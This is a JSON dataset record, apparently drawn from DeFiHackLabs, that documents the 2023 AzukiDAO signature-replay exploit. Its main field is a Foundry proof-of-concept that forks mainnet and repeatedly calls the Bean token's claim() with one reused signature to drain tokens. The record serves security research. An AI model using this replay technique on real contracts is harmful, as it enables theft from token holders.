@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230703_azukidao",
+  "slug": "azukidao_invalidsignatur",
+  "vuln_type": "Invalid signature verification",
+  "protocol_name": "AzukiDAO",
+  "attack_date": "2023-07-03",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "AzukiDAO - Invalid signature verification - Lost: ~$69k - Lost: ~$69k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$69K\n// Attacker : https://etherscan.io/address/0x85d231c204b82915c909a05847cca8557164c75e\n// Vulnerable Contract : https://etherscan.io/address/0x8189afbe7b0e81dae735ef027cd31371b3974feb\n// Attack Tx : https://etherscan.io/tx/0x6233c9315dd3b6a6fcc7d653f4dca6c263e684a76b4ad3d93595e3b8e8714d34\n\n// @Analysis\n// https://twitter.com/sharkteamorg/status/1676892088930271232\n\ninterface IBean is IERC20 {\n    function claim(\n        address[] memory _contracts,\n        uint256[] memory _amounts,\n        uint256[] memory _tokenIds,\n        uint256 _claimAmount,\n        uint256 _endTime,\n        bytes memory _signature\n    ) external;\n}\n\ncontract AzukiTest is Test {\n    IERC20 AZUKI = IERC20(0xED5AF388653567Af2F388E6224dC7C4b3241C544);\n    IBean Bean = IBean(0x8189AFBE7b0e81daE735EF027cd31371b3974FeB);\n    address private constant Elemental = 0xB6a37b5d14D502c3Ab0Ae6f3a0E058BC9517786e;\n    address private constant Beanz = 0x306b1ea3ecdf94aB739F1910bbda052Ed4A9f949;\n    address private constant azukiDAOExploiter = 0x85D231C204B82915c909A05847CCa8557164c75e;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 17_593_308);\n        cheats.label(address(AZUKI), \"AZUKI\");\n        cheats.label(address(Bean), \"Bean\");\n        cheats.label(Elemental, \"Elemental\");\n        cheats.label(Beanz, \"Beanz\");\n        cheats.label(azukiDAOExploiter, \"Azuki DAO Exploiter\");\n    }\n\n    function testExploit() public {\n        deal(address(Bean), azukiDAOExploiter, 0);\n        emit log_named_decimal_uint(\n            \"Attacker balance of Bean token before exploit\", Bean.balanceOf(azukiDAOExploiter), Bean.decimals()\n        );\n        // Arguments for the claim() function calls\n        // Signature: sender + contracts + tokenIds + claimAmount + endTime\n        bytes32 r = 0xd044373fa377c3af4a854829176d14eebc23d96c342401b294f3491f0616559c;\n        bytes32 s = 0x341d0ad6bccd30ed1d09d1b778a4f91738d5105f3986c7e6de9f9df847c90c93;\n        uint8 v = 27;\n        bytes memory signature = abi.encodePacked(r, s, v);\n        assertEq(signature.length, 65);\n\n        address[] memory contracts = new address[](3);\n        contracts[0] = address(AZUKI);\n        contracts[1] = Elemental;\n        contracts[2] = Beanz;\n        uint256[] memory amounts = new uint256[](3);\n        amounts[0] = 1;\n        amounts[1] = 0;\n        amounts[2] = 0;\n        uint256[] memory tokenIds = new uint256[](1);\n        tokenIds[0] = 3748;\n        vm.startPrank(azukiDAOExploiter);\n        // Call claim() 200 times with the same signature. Invalid signature check in Bean token contract.\n        // More iterations possible.\n        for (uint256 i; i < 200; ++i) {\n            Bean.claim(\n                contracts,\n                amounts,\n                tokenIds,\n                31_250 * 1e18,\n                1_688_142_867, // endTime. This value must be specific to the 'endTime' provided in the attack tx. Block.timestamp won't work here.\n                signature\n            );\n        }\n        vm.stopPrank();\n\n        emit log_named_decimal_uint(\n            \"Attacker balance of Bean token after exploit\", Bean.balanceOf(azukiDAOExploiter), Bean.decimals()\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-07/AzukiDAO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$69k"
+  }
+}
